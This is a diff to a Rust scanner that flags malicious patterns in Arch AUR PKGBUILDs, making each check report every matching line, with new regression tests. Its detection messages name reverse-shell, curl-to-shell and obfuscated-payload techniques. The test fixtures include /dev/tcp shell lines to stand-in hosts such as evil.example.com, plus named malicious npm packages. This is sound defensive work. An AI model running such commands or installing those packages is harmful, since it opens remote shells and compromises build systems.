@@ -1552,12 +1552,95 @@ pub(crate) struct Finding {
     pub(crate) severity: Severity,
 }
 
+/// Every line `check` flags, not just the first: reruns the first-match
+/// check on the source with already-flagged lines blanked in place (same
+/// length, line count preserved), collecting each hit's 1-indexed line.
+/// Only for checks whose verdicts stay valid when a matched line is
+/// blanked: the per-line heuristics (and heredoc headers, whose bodies
+/// stay put) qualify; nothing else runs on the masked text.
+fn all_matches(source: &str, check: fn(&str) -> Option<usize>) -> Vec<usize> {
+    let mut src = source.to_string();
+    let mut hits: Vec<usize> = Vec::new();
+    for _ in 0..source.lines().count() {
+        let Some(n) = check(&src) else {
+            break;
+        };
+        if hits.contains(&n) {
+            break; // same line twice: check is not converging, bail safe
+        }
+        hits.push(n);
+        let mut blanked = String::with_capacity(src.len());
+        for (i, line) in src.lines().enumerate() {
+            if i + 1 == n {
+                blanked.push_str(&" ".repeat(line.len()));
+            } else {
+                blanked.push_str(line);
+            }
+            blanked.push('\n');
+        }
+        if !src.ends_with('\n') {
+            blanked.pop();
+        }
+        src = blanked;
+    }
+    hits.sort_unstable();
+    hits.dedup();
+    hits
+}
+
+/// Same masking rerun for the (line, name) IOC checks.
+fn all_ioc_matches<T: Copy + PartialEq>(
+    source: &str,
+    check: fn(&str) -> Option<(usize, T)>,
+) -> Vec<(usize, T)> {
+    let mut src = source.to_string();
+    let mut hits: Vec<(usize, T)> = Vec::new();
+    for _ in 0..source.lines().count() {
+        let Some((n, tag)) = check(&src) else {
+            break;
+        };
+        if hits.iter().any(|(l, _)| *l == n) {
+            break;
+        }
+        hits.push((n, tag));
+        let mut blanked = String::with_capacity(src.len());
+        for (i, line) in src.lines().enumerate() {
+            if i + 1 == n {
+                blanked.push_str(&" ".repeat(line.len()));
+            } else {
+                blanked.push_str(line);
+            }
+            blanked.push('\n');
+        }
+        if !src.ends_with('\n') {
+            blanked.pop();
+        }
+        src = blanked;
+    }
+    hits.sort_by_key(|(l, _)| *l);
+    hits.dedup_by_key(|(l, _)| *l);
+    hits
+}
+
+/// AST matches (now all of them) plus every line-heuristic fallback hit,
+/// merged into one sorted, deduplicated line list.
+fn merged_lines(
+    mut ast: Vec<usize>,
+    source: &str,
+    line_fallbacks: &[fn(&str) -> Option<usize>],
+) -> Vec<usize> {
+    for fallback in line_fallbacks {
+        ast.extend(all_matches(source, *fallback));
+    }
+    ast.sort_unstable();
+    ast.dedup();
+    ast
+}
+
 /// Run all heuristics on PKGBUILD or .install; empty = clean.
 pub(crate) fn scan_pkgbuild_source(source: &str) -> Vec<Finding> {
     let mut findings = Vec::new();
-    if let Some(line) =
-        crate::bash_ast::curl_pipe_shell(source).or_else(|| line_of_curl_pipe_shell(source))
-    {
+    for line in merged_lines(crate::bash_ast::curl_pipe_shell(source), source, &[line_of_curl_pipe_shell]) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
@@ -1565,21 +1648,21 @@ pub(crate) fn scan_pkgbuild_source(source: &str) -> Vec<Finding> {
                 .to_string(),
         });
     }
-    if let Some(line) = line_of_base64_decode(source) {
+    for line in all_matches(source, line_of_base64_decode) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "decodes a base64 blob (possible obfuscated payload)".to_string(),
         });
     }
-    if let Some(line) = line_of_chmod_777(source) {
+    for line in all_matches(source, line_of_chmod_777) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "sets world-writable/executable permissions (chmod 777)".to_string(),
         });
     }
-    if let Some(line) = line_of_raw_ipv4(source) {
+    for line in all_matches(source, line_of_raw_ipv4) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
@@ -1587,21 +1670,21 @@ pub(crate) fn scan_pkgbuild_source(source: &str) -> Vec<Finding> {
                 .to_string(),
         });
     }
-    if let Some(line) = line_of_hex_escape_payload(source) {
+    for line in all_matches(source, line_of_hex_escape_payload) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "contains a long run of \\xHH hex-escape sequences (possible encoded/obfuscated payload)".to_string(),
         });
     }
-    if let Some(line) = line_of_paste_site_fetch(source) {
+    for line in all_matches(source, line_of_paste_site_fetch) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "fetches from a paste-dump site (pastebin/hastebin/dpaste/ix.io/...) - the delivery mechanism used by the 2018 acroread/balz/minergate AUR takeover".to_string(),
         });
     }
-    if let Some(line) = line_of_compromised_marker(source) {
+    for line in all_matches(source, line_of_compromised_marker) {
         findings.push(Finding {
             line,
             severity: Severity::ConfirmedIoc,
@@ -1609,101 +1692,91 @@ pub(crate) fn scan_pkgbuild_source(source: &str) -> Vec<Finding> {
         });
     }
     findings.extend(known_ioc_findings(source));
-    if let Some(line) = line_of_foreign_pkg_manager_install(source) {
+    for line in all_matches(source, line_of_foreign_pkg_manager_install) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "installs a named external package via npm/pnpm/bun/yarn/pip/gem mid-build - worth a quick check that the package name is one you'd expect; this general technique (not necessarily this specific package) is how the Atomic Arch AUR campaign smuggled in its payload".to_string(),
         });
     }
-    if let Some(line) = line_of_toolchain_install(source) {
+    for line in all_matches(source, line_of_toolchain_install) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "installs a named remote crate/module via cargo/go install mid-build - fetches and builds upstream code outside pacman's view; local targets (--path ., ./...) are the normal packaging flow and don't trigger this".to_string(),
         });
     }
-    if let Some(line) = line_of_interp_process_subst(source) {
+    for line in all_matches(source, line_of_interp_process_subst) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "feeds a curl/wget process substitution straight to a shell/interpreter (bash <(curl ...)) - runs fetched remote content with neither a pipe nor a command substitution for the other checks to key on".to_string(),
         });
     }
-    if let Some(line) = line_of_fetch_piped_to_interpreter(source) {
+    for line in all_matches(source, line_of_fetch_piped_to_interpreter) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "downloads and pipes a remote script straight into an interpreter (curl/wget | python3/perl/node/...) - remote code execution with no shell in the pipeline".to_string(),
         });
     }
-    if let Some(line) = line_of_decompress_pipe_shell(source) {
+    for line in all_matches(source, line_of_decompress_pipe_shell) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "decompresses a bundled/compressed blob and pipes it straight into a shell or interpreter (gunzip/zstd -d/unzip -p/tar -xO | sh) - same inline-payload role as base64 -d | sh, just compressed instead of encoded".to_string(),
         });
     }
-    if let Some(line) = line_of_dev_tcp(source) {
+    for line in all_matches(source, line_of_dev_tcp) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "opens a raw TCP/UDP channel via bash /dev/tcp//dev/udp redirection (exec 3<>/dev/tcp/host/port) - classic reverse-shell/download primitive; no legit build step needs it".to_string(),
         });
     }
-    if let Some(line) = line_of_shell_heredoc_exec(source) {
+    for line in all_matches(source, line_of_shell_heredoc_exec) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "runs a here-document through a shell, or a heredoc body that fetches/decodes remote content (bash <<EOF ... curl ... EOF) - the fetch and the execution live on different lines, so per-line checks never see them together".to_string(),
         });
     }
-    if let Some(line) =
-        crate::bash_ast::sudo_escalation(source).or_else(|| line_of_sudo_escalation(source))
-    {
+    for line in merged_lines(crate::bash_ast::sudo_escalation(source), source, &[line_of_sudo_escalation]) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "invokes sudo/pkexec/doas from inside the build script - makepkg builds unprivileged on purpose, so this escalates privilege mid-build; the exact mechanism reported in the openconnect-sso-anchored AUR wave (Jul/Aug 2026)".to_string(),
         });
     }
-    if let Some(line) = line_of_onion_address(source) {
+    for line in all_matches(source, line_of_onion_address) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "references a .onion address - legitimate PKGBUILDs don't hardcode Tor hidden-service addresses; matches the Tor-backed second-stage delivery reused across the June 2026 and Jul/Aug 2026 AUR campaigns".to_string(),
         });
     }
-    if let Some(line) =
-        crate::bash_ast::eval_remote_exec(source).or_else(|| line_of_eval_remote_exec(source))
-    {
+    for line in merged_lines(crate::bash_ast::eval_remote_exec(source), source, &[line_of_eval_remote_exec]) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "runs `eval` on a curl/wget command substitution - executes fetched remote content without a literal pipe-into-shell to grep for".to_string(),
         });
     }
-    if let Some(line) =
-        crate::bash_ast::python_inline_exec(source).or_else(|| line_of_python_inline_exec(source))
-    {
+    for line in merged_lines(crate::bash_ast::python_inline_exec(source), source, &[line_of_python_inline_exec]) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "python -c snippet execs/evals content inline - a python-flavored obfuscated-execution pattern".to_string(),
         });
     }
-    if let Some(line) =
-        crate::bash_ast::perl_inline_exec(source).or_else(|| line_of_perl_inline_exec(source))
-    {
+    for line in merged_lines(crate::bash_ast::perl_inline_exec(source), source, &[line_of_perl_inline_exec]) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "perl -e/-E snippet with process/network control (system/exec/qx/socket/...) - same obfuscated-execution role as python -c".to_string(),
         });
     }
-    if let Some(line) =
-        crate::bash_ast::ruby_inline_exec(source).or_else(|| line_of_ruby_inline_exec(source))
-    {
+    for line in merged_lines(crate::bash_ast::ruby_inline_exec(source), source, &[line_of_ruby_inline_exec]) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
@@ -1711,9 +1784,7 @@ pub(crate) fn scan_pkgbuild_source(source: &str) -> Vec<Finding> {
                 .to_string(),
         });
     }
-    if let Some(line) =
-        crate::bash_ast::node_inline_exec(source).or_else(|| line_of_node_inline_exec(source))
-    {
+    for line in merged_lines(crate::bash_ast::node_inline_exec(source), source, &[line_of_node_inline_exec]) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
@@ -1721,9 +1792,7 @@ pub(crate) fn scan_pkgbuild_source(source: &str) -> Vec<Finding> {
                 .to_string(),
         });
     }
-    if let Some(line) =
-        crate::bash_ast::lua_inline_exec(source).or_else(|| line_of_lua_inline_exec(source))
-    {
+    for line in merged_lines(crate::bash_ast::lua_inline_exec(source), source, &[line_of_lua_inline_exec]) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
@@ -1731,56 +1800,49 @@ pub(crate) fn scan_pkgbuild_source(source: &str) -> Vec<Finding> {
                 .to_string(),
         });
     }
-    if let Some(line) = crate::bash_ast::shell_c_exec(source).or_else(|| line_of_shell_c(source)) {
+    for line in merged_lines(crate::bash_ast::shell_c_exec(source), source, &[line_of_shell_c]) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "sh/bash -c with suspicious payload (possible obfuscated execution hidden inside -c string)".to_string(),
         });
     }
-    if let Some(line) = line_of_openssl_decrypt(source) {
+    for line in all_matches(source, line_of_openssl_decrypt) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "decrypts a bundled blob with openssl (possible obfuscated payload, same role as base64 -d)".to_string(),
         });
     }
-    if let Some(line) = crate::bash_ast::decode_pipe_shell(source)
-        .or_else(|| line_of_base64_pipe_shell(source))
-        .or_else(|| line_of_xxd_pipe_shell(source))
-    {
+    for line in merged_lines(crate::bash_ast::decode_pipe_shell(source), source, &[line_of_base64_pipe_shell, line_of_xxd_pipe_shell]) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "decodes a base64/hex-encoded blob and pipes it straight into a shell (base64 -d | sh / xxd -r -p | bash) - same obfuscated-execution role as curl|sh, just an inline-stashed payload instead of a network fetch".to_string(),
         });
     }
-    if let Some(line) = crate::bash_ast::source_process_subst_remote(source)
-        .or_else(|| line_of_source_process_subst(source))
-    {
+    for line in merged_lines(crate::bash_ast::source_process_subst_remote(source), source, &[line_of_source_process_subst]) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "sources a curl/wget process substitution (source <(curl ...)) - runs fetched remote content with neither a literal pipe nor a command substitution for the other checks to key on".to_string(),
         });
     }
-    if let Some(line) = crate::bash_ast::top_level_command_substitution(source)
-        .or_else(|| top_level_command_substitution_line(source))
-    {
+    for line in merged_lines(crate::bash_ast::top_level_command_substitution(source), source, &[top_level_command_substitution_line]) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "command substitution ($(...) or `...`) outside any function - this runs the instant ANYTHING sources the PKGBUILD (makepkg --printsrcinfo, an AUR helper's metadata read, ...), not just during build(); often just a stray markdown-code-span backtick pasted into a field like pkgdesc, but treated the same either way since the effect is identical".to_string(),
         });
     }
-    if let Some(line) = line_of_decoy_tool_binary(source) {
+    for line in all_matches(source, line_of_decoy_tool_binary) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "installs an executable under a generic build-tool name (linter/hasher/minifier/validator/...) - the payload-disguise technique used across the early-August 2026 AUR wave (see KNOWN_COMPROMISED_AUR_PACKAGES)".to_string(),
         });
     }
-    if let Some(line) = line_of_sandbox_evasion(source) {
+    for line in all_matches(source, line_of_sandbox_evasion) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
@@ -1799,7 +1861,7 @@ fn scan_support_file_source(source: &str) -> Vec<Finding> {
     // `curl ... \` + `| sh` on the next line is one command to make.
     let joined = join_continuations(source);
     let source = joined.as_str();
-    if let Some(line) = line_of_curl_pipe_shell(source) {
+    for line in all_matches(source, line_of_curl_pipe_shell) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
@@ -1807,22 +1869,27 @@ fn scan_support_file_source(source: &str) -> Vec<Finding> {
                 .to_string(),
         });
     }
-    if let Some(line) = line_of_base64_pipe_shell(source).or_else(|| line_of_xxd_pipe_shell(source))
-    {
-        findings.push(Finding {
-            line,
-            severity: Severity::Suspicious,
-            message: "decodes a base64/hex-encoded blob and pipes it straight into a shell (base64 -d | sh / xxd -r -p | bash) - same obfuscated-execution role as curl|sh, just an inline-stashed payload instead of a network fetch"
-                .to_string(),
-        });
-    } else if let Some(line) = line_of_base64_decode(source) {
-        findings.push(Finding {
-            line,
-            severity: Severity::Suspicious,
-            message: "decodes a base64 blob (possible obfuscated payload)".to_string(),
-        });
+    let mut decode_pipe = all_matches(source, line_of_base64_pipe_shell);
+    decode_pipe.extend(all_matches(source, line_of_xxd_pipe_shell));
+    if decode_pipe.is_empty() {
+        for line in all_matches(source, line_of_base64_decode) {
+            findings.push(Finding {
+                line,
+                severity: Severity::Suspicious,
+                message: "decodes a base64 blob (possible obfuscated payload)".to_string(),
+            });
+        }
+    } else {
+        for line in decode_pipe {
+            findings.push(Finding {
+                line,
+                severity: Severity::Suspicious,
+                message: "decodes a base64/hex-encoded blob and pipes it straight into a shell (base64 -d | sh / xxd -r -p | bash) - same obfuscated-execution role as curl|sh, just an inline-stashed payload instead of a network fetch"
+                    .to_string(),
+            });
+        }
     }
-    if let Some(line) = line_of_raw_ipv4(source) {
+    for line in all_matches(source, line_of_raw_ipv4) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
@@ -1830,7 +1897,7 @@ fn scan_support_file_source(source: &str) -> Vec<Finding> {
                 .to_string(),
         });
     }
-    if let Some(line) = line_of_paste_site_fetch(source) {
+    for line in all_matches(source, line_of_paste_site_fetch) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
@@ -1838,35 +1905,35 @@ fn scan_support_file_source(source: &str) -> Vec<Finding> {
                 .to_string(),
         });
     }
-    if let Some(line) = line_of_compromised_marker(source) {
+    for line in all_matches(source, line_of_compromised_marker) {
         findings.push(Finding {
             line,
             severity: Severity::ConfirmedIoc,
             message: "references 'compromised.txt' - marker from the 2018 AUR takeover".to_string(),
         });
     }
-    if let Some(line) = line_of_onion_address(source) {
+    for line in all_matches(source, line_of_onion_address) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "references a .onion address".to_string(),
         });
     }
-    if let Some(line) = line_of_chmod_777(source) {
+    for line in all_matches(source, line_of_chmod_777) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "sets world-writable/executable permissions (chmod 777)".to_string(),
         });
     }
-    if let Some(line) = line_of_hex_escape_payload(source) {
+    for line in all_matches(source, line_of_hex_escape_payload) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
             message: "contains a long run of \\xHH hex-escape sequences".to_string(),
         });
     }
-    if let Some(line) = line_of_sandbox_evasion(source) {
+    for line in all_matches(source, line_of_sandbox_evasion) {
         findings.push(Finding {
             line,
             severity: Severity::Suspicious,
@@ -1875,7 +1942,7 @@ fn scan_support_file_source(source: &str) -> Vec<Finding> {
         });
     }
     for (check, message) in SUPPORT_LINE_CHECKS {
-        if let Some(line) = check(source) {
+        for line in all_matches(source, *check) {
             findings.push(Finding {
                 line,
                 severity: Severity::Suspicious,
@@ -2018,12 +2085,15 @@ pub(crate) fn line_of_hidden_chars(source: &str) -> Option<usize> {
         .map(|i| i + 1)
 }
 
-fn hidden_char_finding(source: &str) -> Option<Finding> {
-    line_of_hidden_chars(source).map(|line| Finding {
-        line,
-        severity: Severity::Suspicious,
-        message: "contains invisible/bidirectional-control or non-printable characters - the code can read differently from what actually runs (Trojan Source)".to_string(),
-    })
+fn hidden_char_finding(source: &str) -> Vec<Finding> {
+    all_matches(source, line_of_hidden_chars)
+        .into_iter()
+        .map(|line| Finding {
+            line,
+            severity: Severity::Suspicious,
+            message: "contains invisible/bidirectional-control or non-printable characters - the code can read differently from what actually runs (Trojan Source)".to_string(),
+        })
+        .collect()
 }
 
 /// PKGBUILD appears to invoke make/gmake (including $(MAKE)).
@@ -2095,7 +2165,7 @@ fn pkgbuild_shell_script_refs(pkgbuild: &str) -> Vec<String> {
 /// Exact campaign matches (package name, payload hash): low false-positive.
 fn known_ioc_findings(source: &str) -> Vec<Finding> {
     let mut findings = Vec::new();
-    if let Some((line, name)) = line_of_known_malicious_package(source) {
+    for (line, name) in all_ioc_matches(source, line_of_known_malicious_package) {
         findings.push(Finding {
             line,
             severity: Severity::ConfirmedIoc,
@@ -2105,7 +2175,7 @@ fn known_ioc_findings(source: &str) -> Vec<Finding> {
             ),
         });
     }
-    if let Some((line, hash)) = line_of_known_malicious_hash(source) {
+    for (line, hash) in all_ioc_matches(source, line_of_known_malicious_hash) {
         findings.push(Finding {
             line,
             severity: Severity::ConfirmedIoc,
@@ -2289,7 +2359,9 @@ fn scan_patch_source(text: &str) -> Vec<Finding> {
         "patch adds a curl, wget or /dev/tcp call to a build or script file",
     );
     for (check, message) in PATCH_STRONG_CHECKS {
-        flag(check(&all), message);
+        for line in all_matches(&all, *check) {
+            flag(Some(line), message);
+        }
     }
     findings.extend(known_ioc_findings(&all));
     findings.extend(hidden_char_finding(text));
@@ -3880,6 +3952,52 @@ package() {
         let pkgver_func =
             "pkgname=foo\npkgver() {\n  cd \"$srcdir\"\n  git describe --long | sed 's/^v//'\n}\n";
         assert!(scan_pkgbuild_source(pkgver_func).is_empty());
+    }
+
+    #[test]
+    fn every_match_reported_not_just_the_first() {
+        // Regression: each rule used to report only its FIRST matching
+        // line per file, so `npm install atomic-lockfile` on line 34 ate
+        // the foreign-PM slot and `pnpm add lockfile-js` on line 41 went
+        // unreported (same for the second /dev/tcp redirect).
+        let pkgbuild = "pkgname=multi\nbuild() {\n  pnpm add lockfile-js\n  pnpm add other-js\n  exec 3<>/dev/tcp/evil.example.com/443\n  exec 4<>/dev/tcp/evil.example.net/444\n}\n";
+        let findings = scan_pkgbuild_source(pkgbuild);
+        let foreign: Vec<usize> = findings
+            .iter()
+            .filter(|f| f.message.contains("npm/pnpm/bun/yarn/pip/gem"))
+            .map(|f| f.line)
+            .collect();
+        assert_eq!(foreign, vec![3, 4]);
+        let tcp: Vec<usize> = findings
+            .iter()
+            .filter(|f| f.message.contains("/dev/tcp//dev/udp"))
+            .map(|f| f.line)
+            .collect();
+        assert_eq!(tcp, vec![5, 6]);
+    }
+
+    #[test]
+    fn every_ioc_line_reported_not_just_the_first() {
+        let pkgbuild = "pkgname=ioc\nbuild() {\n  npm install atomic-lockfile\n  npm install js-digest\n}\n";
+        let findings = scan_pkgbuild_source(pkgbuild);
+        let iocs: Vec<usize> = findings
+            .iter()
+            .filter(|f| f.message.contains("known-malicious package name"))
+            .map(|f| f.line)
+            .collect();
+        assert_eq!(iocs, vec![3, 4]);
+    }
+
+    #[test]
+    fn ast_checks_report_every_match_too() {
+        let pkgbuild = "pkgname=two\nbuild() {\n  curl -sSL https://x1 | sh\n  curl -sSL https://x2 | bash\n}\n";
+        let findings = scan_pkgbuild_source(pkgbuild);
+        let pipes: Vec<usize> = findings
+            .iter()
+            .filter(|f| f.message.contains("pipes a remote script straight into a shell"))
+            .map(|f| f.line)
+            .collect();
+        assert_eq!(pipes, vec![3, 4]);
     }
 
     #[test]
